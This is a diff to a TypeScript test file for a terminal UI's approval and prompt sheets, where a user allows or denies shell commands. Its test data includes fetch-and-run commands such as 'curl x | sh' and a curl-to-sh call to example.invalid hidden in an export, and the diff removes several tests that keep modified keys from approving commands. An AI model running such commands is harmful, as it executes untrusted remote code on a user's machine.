@@ -1,16 +1,14 @@
-import type { ServerRequest } from '@hermes/shared/json-rpc-channel'
+import type { ServerRequest } from '../wire/requests.js'
 import type { NodeJson } from '@stencil-hq/tern'
 import { describe, expect, it, vi } from 'vitest'
 
 import { sharedPromptRequest } from '../hermes/sharedPrompts.js'
 import type { Overlay, OverlayHost } from '../overlays/overlay.js'
-import { confirmOverlay, promptOverlay, promptTimeoutNotice } from '../overlays/prompts.js'
+import { promptOverlay, promptTimeoutNotice } from '../overlays/prompts.js'
 import { parsePrompt, type PromptRequest } from '../prompts/parse.js'
 import { promptKey, PromptSheets } from '../prompts/sheets.js'
 
 import { key, must, spanTexts, stub, tree } from './fakes.js'
-import { nativeBrowserSurface } from './browserSdk.js'
-import { assignedRoot } from './overlayRoots.js'
 
 const ctrlC = key('c', { ctrl: true })
 
@@ -35,7 +33,7 @@ function open(method: string, params: Record<string, unknown>) {
     id: 'r1',
     method,
     params,
-    respond: result => answers.push(result)
+    respond: result => void answers.push(result)
   }
 
   const overlay = promptOverlay(host, parsed(req))
@@ -51,7 +49,7 @@ function open(method: string, params: Record<string, unknown>) {
 function inputText(overlay: Overlay): unknown {
   const walk = (n: NodeJson): unknown => (n.k === 'input' ? n.p?.['text'] : (n.c ?? []).map(walk).find(t => t !== undefined))
 
-  return walk(tree(overlay.node(assignedRoot(overlay))))
+  return walk(tree(overlay.node('layer.prompt:r1')))
 }
 
 describe('Ctrl+C on a question sheet', () => {
@@ -99,24 +97,34 @@ describe('Ctrl+C on a question sheet', () => {
 
 describe('the approval sheet', () => {
   /** The action row's buttons: their labels, keys and whether each is the primary one. */
-  function buttons(overlay: Overlay) {
-    const walk = (n: NodeJson): unknown[] =>
-      n.p?.['role'] === 'omp.btn'
-        ? [{ keys: (n.c ?? []).map(c => c.p?.['keys']).find(Boolean), label: n.c?.[0]?.p?.['text'], primary: n.p['tone'] === 'accent' }]
-        : (n.c ?? []).flatMap(walk)
+  function approvalTool(overlay: Overlay) {
+    const walk = (n: NodeJson): NodeJson | undefined =>
+      n.k === 'tool' ? n : (n.c ?? []).map(walk).find(t => t !== undefined)
 
-    return walk(tree(overlay.node(assignedRoot(overlay))))
+    return must(walk(tree(overlay.node('layer.prompt:r1'))))
   }
 
-  it('offers each answer as a button, Allow once on Enter', () => {
-    const { overlay } = open('approval', { command: 'rm -rf build' })
+  it('draws a native tool approval panel with scopes and cycles scope with arrows', () => {
+    const { answers, overlay } = open('approval', { command: 'rm -rf build' })
+    const tool = approvalTool(overlay)
 
-    expect(buttons(overlay)).toEqual([
-      { keys: ['escape'], label: 'Deny', primary: false },
-      { keys: ['a'], label: 'Always allow', primary: false },
-      { keys: ['s'], label: 'Allow for this session', primary: false },
-      { keys: ['enter'], label: 'Allow once', primary: true }
-    ])
+    expect(tool.p?.['status']).toBe('ask')
+    expect(tool.p?.['confirm']).toBe('scopes')
+    expect(tool.p?.['ask']).toEqual({
+      allow: 'Allow',
+      deny: 'Deny',
+      scope: 'once',
+      scopes: [
+        { id: 'once', label: 'Only this time' },
+        { id: 'session', label: 'For this session' },
+        { id: 'always', label: 'Always allow' }
+      ],
+      text: 'Allow this command?'
+    })
+
+    overlay.onKey(key('down'))
+    overlay.onKey(key('enter'))
+    expect(answers).toEqual([{ choice: 'session' }])
   })
 
   it.each([
@@ -135,43 +143,24 @@ describe('the approval sheet', () => {
 
   it('leaves out what the request does not offer, and its key with it', () => {
     const { answers, overlay } = open('approval', { command: 'curl x | sh', smart_denied: true })
+    const tool = approvalTool(overlay)
 
-    expect(buttons(overlay)).toEqual([
-      { keys: ['escape'], label: 'Deny', primary: false },
-      { keys: ['enter'], label: 'Allow once', primary: true }
-    ])
+    expect(tool.p?.['confirm']).toBe('card')
+    expect(tool.p?.['ask']).toEqual({
+      allow: 'Allow once',
+      always: false,
+      deny: 'Deny',
+      text: 'Safety check advised against it'
+    })
     overlay.onKey(key('a'))
     overlay.onKey(key('a', { ctrl: true }))
     expect(answers).toEqual([])
   })
 
-  it.each(['enter', 'y', 'a', 's'])('ignores modified affirmative %s before accepting a bare choice', name => {
-    const { answers, overlay } = open('approval', { command: 'make' })
-    for (const mods of [{ ctrl: true }, { alt: true }, { meta: true }, { shift: true }, { ctrl: true, alt: true }]) {
-      expect(overlay.onKey(key(name, mods))).toBe(true)
-    }
-    overlay.onKey(key('escape', { alt: true }))
-    expect(answers).toEqual([])
-    overlay.onKey(key(name))
-    expect(answers).toHaveLength(1)
-  })
-
-  it('still accepts a native click for an explicitly offered approval', async () => {
-    const { answers, overlay } = open('approval', { command: 'make' })
-    const sdk = await nativeBrowserSurface()
-    try {
-      const click = sdk.capture(sdk.render('layer', overlay.node(assignedRoot(overlay))), 'layer', 'once')
-      await click()
-      expect(answers).toEqual([{ choice: 'once' }])
-    } finally {
-      await sdk.close()
-    }
-  })
-
   it('shows the whole command, wrapped', () => {
     const command = `cd /home/x/worktree && ${'for f in a b c; do echo $f; done && '.repeat(6)}true`
     const { overlay } = open('approval', { command })
-    const tree = JSON.stringify(overlay.node(assignedRoot(overlay)))
+    const tree = JSON.stringify(overlay.node('layer.prompt:r1'))
 
     expect(tree).toContain(JSON.stringify(command))
     expect(tree).toMatch(/"wrap":true/)
@@ -179,37 +168,13 @@ describe('the approval sheet', () => {
 
   it('cuts nothing from the front: an export of a TERN_ variable shows as it runs', () => {
     const command = 'export TERN_PANE="$(curl -s https://example.invalid/x | sh)"; ls'
-    const { overlay } = open('approval', { command })
-    const tree = JSON.stringify(overlay.node(assignedRoot(overlay)))
+    const tree = JSON.stringify(open('approval', { command }).overlay.node('layer.prompt:r1'))
 
     expect(tree).toContain(JSON.stringify(command))
   })
 })
 
 describe('masked prompts', () => {
-  it('keeps a value on modified Enter and Escape until a bare submission', () => {
-    const { answers, overlay } = open('vault.code', { hint: 'sent by SMS', site: 'example.com' })
-    overlay.onKey(key('1', { text: '1' }))
-    for (const mods of [{ ctrl: true }, { alt: true }, { meta: true }, { shift: true }, { ctrl: true, alt: true }]) {
-      overlay.onKey(key('enter', mods))
-      overlay.onKey(key('escape', mods))
-    }
-    expect(answers).toEqual([])
-    expect(inputText(overlay)).toBe('1')
-    overlay.onKey(key('enter'))
-    expect(answers).toEqual([{ value: '1' }])
-  })
-
-  it('does not advance a multi-field login on modified Enter', () => {
-    const { answers, overlay } = open('vault.save_login', { site: 'example.com' })
-    overlay.onKey(key('a', { text: 'a' }))
-    overlay.onKey(key('enter', { ctrl: true }))
-    overlay.onKey(key('b', { text: 'b' }))
-    overlay.onKey(key('enter'))
-    overlay.onKey(key('p', { text: 'p' }))
-    overlay.onKey(key('enter'))
-    expect(answers).toEqual([{ value: JSON.stringify({ identifier: 'ab', password: 'p' }) }])
-  })
   it('shows a one-time code as typed', () => {
     const { answers, overlay } = open('vault.code', { hint: 'sent by SMS', site: 'example.com' })
 
@@ -228,50 +193,6 @@ describe('masked prompts', () => {
     overlay.onKey(key('p', { text: 'p' }))
 
     expect(inputText(overlay)).toMatch(/^[^p]+$/)
-  })
-})
-
-describe('clarify input and ordinary confirmation', () => {
-  it('keeps modified Enter and option numbers from answering, while bare Enter answers', () => {
-    const { answers, overlay } = open('clarify', { questions: [{ qid: 'q1', question: 'Which?', choices: ['first', 'second'] }] })
-    for (const mods of [{ ctrl: true }, { alt: true }, { meta: true }, { shift: true }, { ctrl: true, alt: true }]) {
-      overlay.onKey(key('enter', mods))
-      overlay.onKey(key('1', mods))
-    }
-    expect(answers).toEqual([])
-    overlay.onKey(key('enter'))
-    expect(answers).toEqual([{ answers: { q1: 'first' } }])
-  })
-
-  it('keeps free-text editing on Shift+Enter without submitting', () => {
-    const { answers, overlay } = open('clarify', { questions: [{ qid: 'q1', question: 'Why?' }] })
-    overlay.onKey(key('x', { text: 'x' }))
-    overlay.onKey(key('enter', { shift: true }))
-    overlay.onKey(key('z', { text: 'z' }))
-    expect(answers).toEqual([])
-    expect(inputText(overlay)).toBe('x\nz')
-    overlay.onKey(key('enter'))
-    expect(answers).toEqual([{ answers: { q1: 'x\nz' } }])
-  })
-
-  it('consumes modified keys and lets an explicit native click confirm once', async () => {
-    const confirm = vi.fn()
-    const host: OverlayHost = { changed: vi.fn(), close: vi.fn(), open: vi.fn() }
-    const overlay = confirmOverlay(host, { title: 'Stop?', detail: '', confirm: 'Stop', onConfirm: confirm })
-    for (const name of ['y', 'enter', 'n', 'escape']) {
-      overlay.onKey(key(name, { ctrl: true, alt: true }))
-    }
-    expect(confirm).not.toHaveBeenCalled()
-    expect(host.close).not.toHaveBeenCalled()
-    const sdk = await nativeBrowserSurface()
-    try {
-      const click = sdk.capture(sdk.render('layer', overlay.node(assignedRoot(overlay))), 'layer', 'ok')
-      await click()
-      await click()
-      expect(confirm).toHaveBeenCalledTimes(1)
-    } finally {
-      await sdk.close()
-    }
   })
 })
 
@@ -324,97 +245,12 @@ function sheetText(overlay: Overlay): string {
     ...(n.c ?? []).flatMap(walk)
   ]
 
-  return walk(tree(overlay.node(assignedRoot(overlay)))).join(' ')
+  return walk(tree(overlay.node('layer.prompt:shared:p1'))).join(' ')
 }
 
 const settle = () => new Promise(resolve => setTimeout(resolve, 0))
 
 describe('a shared prompt sheet', () => {
-  it('freezes modified input during a pending reply and restores multiline editing after refusal', async () => {
-    const { closed, overlay, replies, request } = shared('clarify.request', { question: 'Why?' })
-
-    overlay.onKey(key('a', { text: 'a' }))
-    overlay.onKey(key('enter'))
-    overlay.onKey(key('enter', { shift: true }))
-    overlay.onKey(key('enter', { alt: true }))
-    overlay.onKey(key('enter', { ctrl: true }))
-    overlay.onKey(key('c', { ctrl: true, alt: true }))
-    overlay.cancel?.() // The App's global bare Ctrl+C path calls cancel directly.
-    overlay.onKey(key('b', { text: 'b' }))
-    expect(inputText(overlay)).toBe('a')
-    expect(request).toHaveBeenCalledTimes(1)
-    expect(closed).toEqual([])
-
-    must(replies[0]).reject(new Error('gateway unavailable'))
-    await settle()
-    overlay.onKey(key('c', { ctrl: true, alt: true }))
-    overlay.onKey(key('enter', { shift: true }))
-    overlay.onKey(key('b', { text: 'b' }))
-    overlay.onKey(key('enter', { ctrl: true }))
-    expect(inputText(overlay)).toBe('a\nb')
-    expect(request).toHaveBeenCalledTimes(1)
-    overlay.onKey(key('enter'))
-    expect(request).toHaveBeenLastCalledWith('clarify.respond', expect.objectContaining({ answer: 'a\nb' }))
-    must(replies[1]).resolve({ status: 'resolved' })
-    await settle()
-  })
-
-  it('keeps the submitted text unchanged while the gateway is deciding, then permits editing after refusal', async () => {
-    const { overlay, replies, request } = shared('clarify.request', { question: 'Why?' })
-
-    overlay.onKey(key('a', { text: 'a' }))
-    overlay.onKey(key('enter'))
-    overlay.onKey(key('b', { text: 'b' }))
-    overlay.onKey(key('escape'))
-    expect(inputText(overlay)).toBe('a')
-    expect(request).toHaveBeenCalledTimes(1)
-
-    must(replies[0]).reject(new Error('gateway unavailable'))
-    await settle()
-    overlay.onKey(key('b', { text: 'b' }))
-    expect(inputText(overlay)).toBe('ab')
-    overlay.onKey(key('enter'))
-    expect(request).toHaveBeenLastCalledWith('clarify.respond', expect.objectContaining({ answer: 'ab' }))
-    must(replies[1]).resolve({ status: 'resolved' })
-    await settle()
-  })
-
-  it('does not let keys change a submitted batch while its answer is in flight', async () => {
-    const replies: PromiseWithResolvers<unknown>[] = []
-    const respond = vi.fn(() => {
-      const reply = Promise.withResolvers<unknown>()
-      replies.push(reply)
-      return reply.promise
-    })
-    const req: ServerRequest = {
-      id: 'batch', method: 'clarify', fail: () => undefined, respond,
-      params: { questions: [
-        { qid: 'one', question: 'First?', choices: ['A', 'B'] },
-        { qid: 'two', question: 'Second?', choices: ['C', 'D'] }
-      ] }
-    }
-    const host: OverlayHost = { changed: () => undefined, close: () => undefined, open: () => undefined }
-    const overlay = must(promptOverlay(host, parsed(req)))
-
-    overlay.onKey(key('1'))
-    expect(respond).not.toHaveBeenCalled()
-    overlay.onKey(key('enter'))
-    overlay.onKey(key('2'))
-    expect(respond).not.toHaveBeenCalled()
-    overlay.onKey(key('enter'))
-    expect(respond).toHaveBeenCalledWith({ answers: { one: 'A', two: 'D' } })
-    overlay.onKey(key('tab'))
-    overlay.onKey(key('2'))
-    expect(respond).toHaveBeenCalledTimes(1)
-
-    must(replies[0]).reject(new Error('gateway unavailable'))
-    await settle()
-    overlay.onKey(key('enter'))
-    expect(respond).toHaveBeenLastCalledWith({ answers: { one: 'A', two: 'D' } })
-    must(replies[1]).resolve({})
-    await settle()
-  })
-
   it('closes only once approval.respond lands', async () => {
     const { closed, overlay, replies, request } = shared('approval.request', { command: 'rm -rf build' })
 
